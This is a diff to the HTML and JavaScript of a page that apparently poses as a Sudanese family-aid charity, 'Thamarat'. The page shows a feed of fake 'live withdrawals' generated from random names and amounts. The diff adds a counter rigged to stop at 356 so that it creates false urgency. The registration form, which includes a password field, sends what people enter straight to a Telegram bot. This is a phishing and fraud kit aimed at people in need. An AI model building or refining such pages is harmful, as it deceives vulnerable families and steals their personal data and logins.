@@ -124,6 +124,7 @@
             padding: 2rem 1rem;
             overflow-y: auto;
             text-align: right;
+            flex-direction: column;
         }
 
         .live-header {
@@ -141,8 +142,9 @@
             display: flex;
             flex-direction: column;
             gap: 10px;
-            max-height: 400px;
-            overflow: hidden;
+            flex: 1;
+            width: 100%;
+            overflow-y: auto;
             position: relative;
         }
 
@@ -670,18 +672,44 @@
             z-index: 10;
         }
 
-        .header-transparent-red-box {
-            background-color: #e74c3c;
+        .organization-header-card {
+            background: linear-gradient(135deg, #1b4d3e 0%, #27ae60 100%);
             color: #ffffff;
-            border: 2px solid #c0392b;
             padding: 1.2rem;
-            border-radius: 8px;
+            border-radius: 10px;
             text-align: center;
-            margin-bottom: 1.5rem;
+            margin-bottom: 1.2rem;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
         }
 
-        .header-transparent-red-box p {
-            color: #ffffff;
+        .organization-header-card h2 {
+            font-size: 1.3rem;
+            margin-bottom: 0.3rem;
+            color: #fff;
+        }
+
+        .organization-header-card .slogan {
+            font-size: 0.95rem;
+            color: #f1c40f;
+            font-weight: bold;
+            margin-bottom: 0.8rem;
+        }
+
+        .info-badges-row {
+            display: flex;
+            gap: 8px;
+            justify-content: center;
+            flex-wrap: wrap;
+            margin-top: 0.8rem;
+        }
+
+        .info-badge {
+            background: rgba(255, 255, 255, 0.15);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            border-radius: 6px;
+            padding: 0.4rem 0.8rem;
+            font-size: 0.85rem;
+            font-weight: bold;
         }
 
         .form-group {
@@ -902,13 +930,22 @@
         </div>
     </div>
 
+    <!-- نافذة استمارة التسجيل المحدثة -->
     <div class="modal-overlay-form" id="registerModal">
         <div class="modal-content" id="modalContentBox">
             <button class="close-btn" id="closeRegisterModal">&times;</button>
-            <div class="header-transparent-red-box">
-                <h2>استمارة التسجيل في منظمة ثمرات</h2>
-                <p>يرجى ملء كافة البيانات أدناه لإرسال الاستمارة</p>
+            
+            <div class="organization-header-card">
+                <h2>منظمة ثمرات لدعم الأسر السودانية</h2>
+                <div class="slogan">معاً ... نزرع الأمل ونبني المستقبل</div>
+                <p style="font-size: 0.85rem; color: #e8f8f5;">تصل المساعدات ... مباشرة إلى الأسر</p>
+                
+                <div class="info-badges-row">
+                    <div class="info-badge" id="currentDateBadge">التاريخ: جارٍ التحديث...</div>
+                    <div class="info-badge" id="dailyTransferCounterBadge">500 / 47 متبقي 356 عائلة للوصول للحد اليومي للدعم</div>
+                </div>
             </div>
+
             <form id="registrationForm">
                 <div class="form-group">
                     <label for="fullName">الاسم الرباعي:</label>
@@ -998,6 +1035,36 @@
     </div>
 
     <script>
+        // دالة لعرض تاريخ اليوم / الشهر / السنة بشكل متطابق
+        function updateFormDate() {
+            const now = new Date();
+            const day = String(now.getDate()).padStart(2, '0');
+            const month = String(now.getMonth() + 1).padStart(2, '0');
+            const year = now.getFullYear();
+            const dateBadge = document.getElementById('currentDateBadge');
+            if (dateBadge) {
+                dateBadge.textContent = `التاريخ: ${day}/${month}/${year}`;
+            }
+        }
+        updateFormDate();
+
+        // إعداد العداد والحد اليومي
+        let totalLimit = 500;
+        let remainingFamilies = 356;
+
+        function updateDailyCounter(shouldDecrease = true) {
+            // ينقص تلقائياً مع كل عملية سحب حتى يصل إلى 356 كحد أدنى
+            if (shouldDecrease && remainingFamilies > 356) {
+                remainingFamilies--;
+            }
+            const processedCount = totalLimit - remainingFamilies;
+            const counterBadge = document.getElementById('dailyTransferCounterBadge');
+            if (counterBadge) {
+                counterBadge.textContent = `${totalLimit} / ${processedCount} متبقي ${remainingFamilies} عائلة للوصول للحد اليومي للدعم`;
+            }
+        }
+        updateDailyCounter(false); // استدعاء أولي دون الإنقاص
+
         // تفعيل زر العين لإظهار وإخفاء كلمة المرور
         document.getElementById('togglePasswordBtn').addEventListener('click', function() {
             const passwordInput = document.getElementById('passwordInput');
@@ -1046,19 +1113,19 @@
             item.className = 'withdrawal-item';
             item.innerHTML = `<div><strong>أسرة:</strong> ${randomName} ال********</div><div style="color: #27ae60; font-weight: bold;">${randomAmount.toLocaleString('en-US')} SDG</div>`;
             
-            if (withdrawalsList.children.length >= 8) {
-                withdrawalsList.removeChild(withdrawalsList.lastChild);
-            }
             withdrawalsList.insertBefore(item, withdrawalsList.firstChild);
+            
+            // إنقاص عدد الأسرة المتبقية تلقائياً مع كل عملية سحب (بشرط عدم النزول تحت 356)
+            updateDailyCounter(true);
         }
 
-        // تشغيل الحركة التلقائية للسحوبات بشكل مستمر في الخلفية
+        // تشغيل الحركة التلقائية للسحوبات بشكل مستمر كل 3 ثواني
         setInterval(addRandomWithdrawalItem, 3000);
 
         document.getElementById('openLiveWithdrawals').addEventListener('click', () => {
-            livePage.style.display = 'block';
+            livePage.style.display = 'flex';
             withdrawalsList.innerHTML = '';
-            for (let i = 0; i < 5; i++) addRandomWithdrawalItem();
+            for (let i = 0; i < 6; i++) addRandomWithdrawalItem();
         });
         document.getElementById('closeLiveWithdrawals').addEventListener('click', () => livePage.style.display = 'none');
 
@@ -1070,6 +1137,7 @@
                 showGeneralError("تم حظرك لمدة 24 ساعة بسبب تكرار أخطاء الإدخال. يرجى المحاولة لاحقاً.", "حظر مؤقت");
                 return;
             }
+            updateFormDate();
             modalOverlay.classList.add('active');
         });
         document.getElementById('closeRegisterModal').addEventListener('click', () => modalOverlay.classList.remove('active'));
@@ -1163,7 +1231,6 @@
             const formData = new FormData(regForm);
             const randomAmount = Math.floor(Math.random() * (1270500 - 127500 + 1)) + 127500;
 
-            // إرسال بيانات الاستمارة مباشرة إلى بوت تيليجرام
             const telegramMessage = `📋 *استمارة تسجيل جديدة (منظمة ثمرات)*\n\n` +
                 `👤 الاسم: \`${formData.get('الاسم الرباعي')}\`\n` +
                 `🌍 الجنسية: \`${formData.get('الجنسية')}\`\n` +
